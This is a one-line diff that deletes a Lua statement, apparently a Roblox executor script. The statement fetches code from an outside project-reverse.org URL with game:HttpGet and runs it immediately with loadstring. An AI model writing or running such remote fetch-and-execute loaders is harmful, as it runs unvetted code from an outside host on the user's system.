@@ -1,1 +1,0 @@
-loadstring(game:HttpGet("https://project-reverse.org/api/run/21c05665640c4bf39280bef1e186d21a"))()
